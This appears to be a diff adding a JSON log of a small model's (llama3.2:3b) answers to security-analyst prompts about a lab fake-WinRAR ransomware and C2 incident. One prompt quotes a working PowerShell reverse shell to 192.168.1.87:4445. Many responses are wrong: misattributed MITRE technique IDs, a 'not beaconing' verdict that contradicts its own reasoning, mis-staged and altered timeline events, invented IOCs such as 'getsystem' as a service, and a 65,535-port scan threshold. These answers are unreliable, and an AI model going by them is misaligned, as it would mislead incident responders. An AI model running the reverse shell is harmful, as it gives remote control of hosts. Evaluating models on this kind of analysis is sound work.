@@ -1,0 +1,79 @@
+[
+ {
+  "id": "P1_alert_triage",
+  "purpose": "Triage one Splunk/nta_lab alert: true/false positive, severity, MITRE technique, next 3 actions",
+  "prompt": "Alert record (JSON):\n{\n \"alert\": \"NTA - C2 connection to 4444-4445 (Sysmon EID 3)\",\n \"time\": \"2026-12-03 10:45:08\",\n \"host\": \"DESKTOP-S2FPJLL\",\n \"image\": \"C:\\\\Users\\\\Soso\\\\AppData\\\\Roaming\\\\Microsoft\\\\Windows\\\\WinRarUpdate.exe\",\n \"src_ip\": \"192.168.1.152\",\n \"dest_ip\": \"192.168.1.87\",\n \"dest_port\": \"4444\",\n \"signed\": \"false\",\n \"parent\": \"WinRAR_Update_v7.01.exe (downloaded from MailHog attachment at 10:42:14)\"\n}\n\nAnswer in JSON with keys: verdict (true_positive|false_positive|needs_more_data), severity (low|medium|high|critical), mitre (list of technique IDs), reason (one sentence), next_actions (list of 3).",
+  "response": "{\n  \"verdict\": \"true_positive\",\n  \"severity\": \"high\",\n  \"mitre\": [\"T1003\", \"T1210\"],\n  \"reason\": \"C2 connection detected from 192.168.1.152 to 192.168.1.87 on port 4444\",\n  \"next_actions\": [\n    \"Verify the legitimacy of the WinRARUpdate.exe file\",\n    \"Check the MailHog attachment for any suspicious activity\",\n    \"Monitor the system for further C2 connections\"\n  ]\n}",
+  "seconds": 15.0,
+  "eval_count": 112,
+  "prompt_eval_count": 267,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:48:39.7996616Z"
+ },
+ {
+  "id": "P2_beacon_analysis",
+  "purpose": "Decide whether a periodic connection pattern is beaconing",
+  "prompt": "Network statistics from a PCAP:\nVictim 192.168.1.152 -> 192.168.1.87 TCP/4445. 150 SYN, 150 RST/ACK replies (port closed). 15 bursts of 10 SYNs, each burst lasts 2.6-3.1 s. Interval between burst starts: mean 32.23 s, standard deviation 0.20 s, min 32.06 s, max 32.64 s (cv 0.6%). First 10:43:19, last 10:50:50 PST. No payload bytes.\n\nIs this beaconing? Answer with: verdict, the interval, the jitter, why it is or is not human activity, and one detection threshold an analyst could use.",
+  "response": "Verdict: Not beaconing.\n\nInterval: 32.23 s (mean), 0.20 s (std dev), 32.06 s (min), 32.64 s (max)\n\nJitter: 0.6% (standard deviation of interval between burst starts)\n\nWhy it is not human activity: The bursts of 10 SYN packets each lasting 2.6-3.1 s, with a consistent interval between burst starts, suggest a coordinated and automated attack. The lack of payload bytes and the specific TCP port used (4445) also indicate a potential botnet or malware activity.\n\nDetection threshold: A reasonable threshold for detection could be a burst of 5 SYN packets within a 1-second window, with an interval of less than 30 seconds between bursts. This would require the analyst to investigate further to confirm the nature of the activity.",
+  "seconds": 11.1,
+  "eval_count": 178,
+  "prompt_eval_count": 225,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:48:50.8632969Z"
+ },
+ {
+  "id": "P3_command_explain",
+  "purpose": "Explain a command line found in Security 4688 / Sysmon 1",
+  "prompt": "Command line seen on a workstation (parent process WinRarUpdate.exe):\npowershell.exe -WindowStyle Hidden -c while($true){try{$c=New-Object System.Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$o=([text.encoding]::ASCII).GetBytes($r);$s.Write($o,0,$o.Length)};$c.Close()}catch{};Start-Sleep 30}\n\nExplain step by step what it does, which MITRE ATT&CK techniques it maps to, and whether it is malicious.",
+  "response": "**Step-by-Step Explanation:**\n\n1. The command creates a new instance of PowerShell with the `WindowStyle Hidden` parameter, which hides the PowerShell window from the user.\n2. The command enters an infinite loop (`while ($true)`) that runs continuously.\n3. Inside the loop, it attempts to establish a TCP connection to `192.168.1.87` on port 4445 using the `TCPClient` class.\n4. If the connection is successful, it gets the underlying stream (`$s`) from the `TCPClient`.\n5. It creates a byte array (`$b`) with a length of 65535, which is the maximum possible value for a byte array in PowerShell.\n6. The command then enters another loop that reads data from the stream (`$s`) into the byte array (`$b`) until no more data is available (`$i -ne 0`).\n7. Once data is read, it converts the byte array to a string (`$d`) using the ASCII encoding.\n8. The command then executes the string as a PowerShell command (`iex $d 2>&1|Out-String`) and captures the output.\n9. The output is then encoded back into a byte array (`$o`) using the ASCII encoding.\n10. The encoded byte array is written back to the stream (`$s`).\n11. The connection is then closed (`$c.Close()`).\n\n**MITRE ATT&CK Techniques:**\n\nThis command maps to the following MITRE ATT&CK techniques:\n\n* T1210: Establishing a persistent TCP connection to a command and control (C2) server\n* T1211: Establishing a persistent TCP connection to a C2 server using a client-side application\n* T1212: Establishing a persistent TCP connection to a C2 server using a client-side application with elevated privileges\n\n**Malicious Intent:**\n\nBased on the evidence, this command appears to be malicious. The use of PowerShell with the `WindowStyle Hidden` parameter suggests that the user is attempting to hide their activities. The establishment of a persistent TCP connection to a C2 server, as well as the execution of arbitrary PowerShell commands, are indicative of a command and control (C2) operation. The fact that the command is using a client-side application to establish the connection and execute commands further suggests that it is a C2 operation.",
+  "seconds": 28.7,
+  "eval_count": 489,
+  "prompt_eval_count": 253,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:49:19.5078037Z"
+ },
+ {
+  "id": "P4_killchain_summary",
+  "purpose": "Turn a process tree / event timeline into kill-chain stages",
+  "prompt": "Host timeline (PST):\n10:42:14 victim downloads WinRAR_Update_v7.01.exe from MailHog 192.168.1.87:8025\n10:42:40 WinRAR_Update_v7.01.exe runs elevated (PID 9132)\n10:42:40 hidden powershell Set-MpPreference -DisableRealtimeMonitoring $true\n10:42:41 copy to %APPDATA%\\Microsoft\\Windows\\WinRarUpdate.exe and original deleted\n10:42:41 6 files renamed *.locked, README_Black_Eagle.txt created\n10:42:41 netsh advfirewall firewall add rule x4 (4444 in/out, 4445 out, program allow)\n10:42:43 scheduled task WindowsRarUpdate /sc onlogon /rl HIGHEST; HKCU Run WindowsRarUpdate\n10:42:52 decoy winrar-x64-701.exe (signed) launched\n10:43:04 TCP 192.168.1.152 -> 192.168.1.87:4444 established\n10:43:07-10:43:14 Defender 5013 x12 Tamper Protection blocked changes\n10:43:19 PowerShell reverse shell retries to :4445 every ~32 s\n10:44:29 service rylubd: cmd.exe /c echo rylubd > \\\\.\\pipe\\rylubd (SYSTEM)\n10:46:16 WinRarUpdate.exe opens lsass.exe (Sysmon 10)\n10:43:14-10:49:44 273.85 MB sent victim -> attacker on 4444\n\nGroup these events into attack stages (delivery, execution, defense evasion, persistence, impact, C2, privilege escalation). For each stage give the time and the evidence line. Do not add events that are not listed.",
+  "response": "Here are the attack stages with the corresponding times and evidence lines:\n\n**Delivery**\n10:42:14 - Victim downloads WinRAR_Update_v7.01.exe from MailHog\n\n**Execution**\n10:42:40 - WinRAR_Update_v7.01.exe runs elevated (PID 9132)\n10:42:40 - Hidden PowerShell Set-MpPreference -DisableRealtimeMonitoring $true\n10:42:41 - Copy to %APPDATA%\\Microsoft\\Windows\\WinRarUpdate.exe and original deleted\n10:42:41 - 6 files renamed *.locked, README_Black_Eagle.txt created\n10:42:41 - Netsh advfirewall firewall add rule x4 (4444 in/out, 4445 out, program allow)\n\n**Defense Evasion**\n10:43:04 - TCP 192.168.1.152 -> 192.168.1.87:4444 established\n10:43:07-10:43:14 - Defender 5013 x12 Tamper Protection blocked changes\n10:43:19 - PowerShell reverse shell retries to :4445 every ~32 s\n\n**Persistence**\n10:43:43 - Scheduled task WindowsRarUpdate /sc onlogon /rl HIGHEST; HKCU Run WindowsRarUpdate\n10:46:16 - WinRarUpdate.exe opens lsass.exe (Sysmon 10)\n\n**Impact**\n10:44:29 - Service rylubd: cmd.exe /c echo rylubd > \\\\.\\pipe\\rylubd (SYSTEM)\n\n**C2**\n10:43:14 - 273.85 MB sent victim -> attacker on 4444",
+  "seconds": 22.3,
+  "eval_count": 349,
+  "prompt_eval_count": 451,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:49:41.7863688Z"
+ },
+ {
+  "id": "P5_ioc_extract",
+  "purpose": "Extract IOCs from free text into structured JSON",
+  "prompt": "Extract every indicator of compromise from this text. Answer in JSON: {\"ips\":[], \"ports\":[], \"files\":[], \"hashes\":[], \"registry\":[], \"tasks\":[], \"services\":[], \"urls\":[]}. Only copy values that appear in the text.\n\nText:\nPayload WinRarUpdate.exe 4,255,744 bytes SHA256 8166b83c45ad29f3cf92a48298ed74b447f638981a86d8b1f869b855571f84e6 dropped in C:\\Users\\Soso\\AppData\\Roaming\\Microsoft\\Windows\\. Delivered as WinRAR_Update_v7.01.exe from http://192.168.1.87:8025/api/v1/messages/<id>/mime/part/1/download. C2 192.168.1.87 on TCP 4444 (Meterpreter) and 4445 (PowerShell reverse shell). Persistence HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsRarUpdate and scheduled task \\WindowsRarUpdate. Service rylubd created for getsystem. Ransom note README_Black_Eagle.txt, encrypted files *.locked. Firewall rules named 'Windows Telemetry', 'Windows Update Service', 'WinRAR Application'.",
+  "response": "{\n  \"ips\": [\"192.168.1.87\"],\n  \"ports\": [4444, 4445],\n  \"files\": [\"C:\\\\Users\\\\Soso\\\\AppData\\\\Roaming\\\\Microsoft\\\\Windows\\\\.\\\\WinRarUpdate.exe\", \"C:\\\\Users\\\\Soso\\\\AppData\\\\Roaming\\\\Microsoft\\\\Windows\\\\.\\\\WinRAR_Update_v7.01.exe\", \"README_Black_Eagle.txt\", \"*.locked\"],\n  \"hashes\": [\"SHA256 8166b83c45ad29f3cf92a48298ed74b447f638981a86d8b1f869b855571f84e6\"],\n  \"registry\": [\"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\WindowsRarUpdate\", \"HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\WindowsRarUpdate\"],\n  \"tasks\": [\"\\\\WindowsRarUpdate\"],\n  \"services\": [\"rylubd\", \"getsystem\"],\n  \"urls\": [\"http://192.168.1.87:8025/api/v1/messages/<id>/mime/part/1/download\"]\n}",
+  "seconds": 16.3,
+  "eval_count": 241,
+  "prompt_eval_count": 326,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:49:57.997465Z"
+ },
+ {
+  "id": "P6_fp_review",
+  "purpose": "Check whether an IDS alert is a false positive",
+  "prompt": "IDS rule and its hits:\nRule sid 1000008 'Possible TCP port scan (>= 100 SYNs from one source in 10 s)': flags:S; threshold type threshold, track by_src, count 100, seconds 10. Hits on W1 PCAP: 8 alerts, all source 192.168.1.152. In those 10 s windows the source sent SYNs to only ONE destination port (192.168.1.87:4445); maximum distinct destination ports in any 10 s window = 5 for the whole PCAP. Each SYN was answered by RST/ACK.\n\nIs the alert a true port scan? Explain using the data, and propose a better detection logic.",
+  "response": "Based on the evidence, the alert is not a true port scan. Here's why:\n\n* The source IP address (192.168.1.152) is sending a large number of SYNs (>= 100) in a short time frame (10 seconds), which could indicate a port scan.\n* However, the source is sending SYNs to only one destination port (192.168.1.87:4445) in each 10-second window, which is a relatively small number of ports.\n* The maximum distinct destination ports in any 10-second window is 5, which is much lower than the typical threshold for a port scan (e.g., 65,535 ports).\n* Each SYN is answered with RST/ACK, which suggests that the destination host is responding to the probe, rather than ignoring it.\n\nA better detection logic could be:\n\n* Rule sid 1000008 'Possible TCP port scan (>= 100 SYNs from one source in 10 s)': flags:S; threshold type threshold, track by_src, count 100, seconds 10.\n* However, add an additional condition to require that:\n\t+ The source IP address is sending SYNs to more than 5 distinct destination ports in any 10-second window.\n\t+ The destination ports are not responding with RST/ACK (i.e., the destination host is ignoring the probe).\n\nThis revised logic would be more specific and accurate, as it would require the source IP address to be sending a larger number of probes to multiple ports, and the destination host to be ignoring the probes.",
+  "seconds": 18.9,
+  "eval_count": 323,
+  "prompt_eval_count": 211,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:50:16.9114308Z"
+ },
+ {
+  "id": "P7_exec_summary",
+  "purpose": "Draft an executive summary for managers (validated by a human before use)",
+  "prompt": "Facts (all confirmed):\n- 3 Dec 2026 10:42 PST, lab workstation PC1_V ran a fake WinRAR update delivered as an email attachment (MailHog).\n- It tried to disable Microsoft Defender (12 attempts blocked by Tamper Protection), added firewall rules, installed persistence (Run key + scheduled task), XOR-encrypted 6 files (*.locked) and left a ransom note.\n- It opened 2 Meterpreter sessions to 192.168.1.87:4444 and sent 273.85 MB to the attacker; it obtained SYSTEM via getsystem.\n- Splunk alerts fired within 1-5 minutes for C2, persistence, suspicious process, hidden PowerShell, threat intel. Defender tampering alert missed (fixed later). Live Suricata could not see the traffic (sensor placement).\n- At 11:31 the sessions were still active: not contained. Containment is pending the owner's decision.\n\nWrite a 120-word executive summary for non-technical managers: what happened, impact, whether it is contained, top 3 actions. Do not invent numbers.",
+  "response": "Executive Summary:\n\nA sophisticated cyber attack occurred on our lab workstation PC1_V on December 3, 2026. The attacker delivered a fake WinRAR update via email attachment, which attempted to disable Microsoft Defender and install persistence. The attack resulted in the creation of two Meterpreter sessions, which were used to exfiltrate sensitive data. The attack was detected by Splunk alerts, but the tampering alert was initially missed. The sessions remain active, and containment is pending owner's decision. The impact is significant, and immediate action is required to mitigate further damage. Top 3 actions: (1) Contain the attack, (2) Conduct a thorough forensic analysis, and (3) Implement enhanced security measures to prevent similar attacks in the future.",
+  "seconds": 9.8,
+  "eval_count": 153,
+  "prompt_eval_count": 289,
+  "model": "llama3.2:3b",
+  "created_at": "2026-12-03T21:50:26.7031425Z"
+ }
+]
